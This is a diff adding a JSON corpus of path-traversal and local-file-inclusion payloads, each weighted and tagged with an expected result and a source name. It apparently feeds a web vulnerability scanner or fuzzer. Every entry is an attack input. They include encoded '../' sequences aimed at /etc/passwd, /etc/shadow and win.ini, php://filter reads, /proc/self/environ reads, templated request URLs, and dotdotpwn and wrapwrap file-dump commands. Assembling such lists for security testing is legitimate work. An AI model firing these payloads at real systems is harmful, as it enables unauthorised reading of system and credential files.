@@ -1,0 +1,355 @@
+[
+ {
+  "payload": "php://filter/convert.base64-encode/resource=index.php",
+  "expect": "file",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "..\\..\\..\\..\\..\\windows\\win.ini",
+  "expect": "file",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "....//....//....//....//etc/passwd",
+  "expect": "file",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+  "expect": "file",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "../../../../../../etc/passwd",
+  "expect": "file",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "perl dotdotpwn.pl -h 10.10.10.10 -m ftp -t 300 -f /etc/shadow -s -q -b",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "../",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "..\\",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "..\\/",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "%2e%2e%2f",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "%252e%252e%252f",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/static/%255c%255c..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/windows/win.ini",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/spring-mvc-showcase/resources/%255c%255c..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/..%255c/windows/win.ini",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "..././",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "...\\.\\",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/.../.../.../.../.../.../.../.../.../windows/win.ini",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/.%00./.%00./etc/passwd",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/wlmeng/../../../../../../../../../../../etc/passwd%00index.htm",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\\\\localhost\\c$\\windows\\win.ini",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/admin/Foobar/(S(X))/../(S(X))/main.aspx",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "url:file:///etc/passwd",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/issue",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/group",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/hosts",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/motd",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/[0-9]*/fd/[0-9]*   # first number is the PID, second is the filedescriptor",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/self/environ",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/version",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/cmdline",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/sched_debug",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/mounts",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/net/arp",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/net/route",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/net/tcp",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/net/udp",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/self/cwd/index.php",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/proc/self/cwd/main.py",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/passwd",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/shadow",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/etc/mysql/my.cnf",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "C:\\Windows\\win.ini",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "GET vulnerable.php?filename=../../../proc/self/environ HTTP/1.1",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "login=1&user=admin&pass=password&lang=/../../../../../../../../../var/lib/php5/sess_i56kgbsq9rm8ndg3qbarhsbm27",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{{BaseURL}}/index.php?option=com_webtv&controller=../../../../../../../../../../etc/passwd%00",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "./wrapwrap.py /etc/passwd 'PREFIX' 'SUFFIX' 1000",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "./wrapwrap.py /etc/passwd '{\"message\":\"' '\"}' 1000",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "./wrapwrap.py /etc/passwd '<root><name>' '</name></root>' 1000",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "./lightyear.py /etc/passwd # dump a file!",
+  "expect": "file",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
